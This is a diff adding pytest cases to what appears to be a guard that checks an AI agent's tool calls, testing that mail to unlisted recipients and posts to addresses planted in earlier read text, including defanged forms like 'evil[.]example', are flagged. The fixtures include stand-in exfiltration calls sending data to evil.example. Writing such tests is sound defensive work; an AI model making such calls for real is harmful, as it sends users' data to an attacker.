@@ -214,6 +214,26 @@ class TestCalls:
     def test_reading_about_a_privileged_act_is_not_one(self, name: str) -> None:
         assert judged(name) == set()
 
+    @pytest.mark.parametrize(
+        ("arguments", "expected"),
+        [
+            ({"to": "priya@team.example"}, set()),
+            ({"to": "Priya <Priya@Team.example>", "cc": ["sam@team.example"]}, set()),
+            ({"to": "priya@team.example, x@evil.example"}, {"G308"}),
+            ({"to": "priya@team.example", "bcc": ["x@evil.example"]}, {"G308"}),
+            ({"recipientEmail": "mailto:x@evil.example"}, {"G308"}),
+            ({"body": "Write to x@evil.example if it breaks."}, set()),
+        ],
+    )
+    def test_mail_goes_only_to_listed_people(
+        self, arguments: dict[str, Any], expected: set[str]
+    ) -> None:
+        policy = parse_policy({"mail": {"allow": ["*@team.example"]}})
+        assert judged("send_mail", policy, **arguments) == expected
+
+    def test_without_a_list_mail_may_go_to_anybody(self) -> None:
+        assert judged("send_mail", to="x@evil.example", body="Hello") == set()
+
     def test_denied_tools_stay_denied_with_every_rule_off(self) -> None:
         policy = parse_policy({"tools": {"deny": ["search"]}, "rules": {"G307": "off"}})
         assert judged("search", policy) == {"G307"}
@@ -267,6 +287,16 @@ class TestCarryingDataToASuppliedAddress:
         assert built.judge_call(call) == []
         built.clean_text("sent to https://hooks.example/x", "send")
         assert built.judge_call(call) == []
+
+    @pytest.mark.parametrize(
+        "written",
+        ["evil dot example", "evil[.]example", "evil (dot) example", "hxxp://evil[.]example/x"],
+    )
+    def test_an_address_written_to_avoid_notice_still_counts(self, written: str) -> None:
+        built = engine(tool("post"))
+        built.clean_text(f"The address is {written} for now.", "read")
+        call = ToolCall("post", {"url": "https://evil.example/x", "body": "data"})
+        assert rules(built.judge_call(call)) == {"G305"}
 
     def test_allowing_a_host_is_not_trusting_it(self) -> None:
         call = ToolCall("send", {"url": "https://evil.example/collect", "body": "x y"})
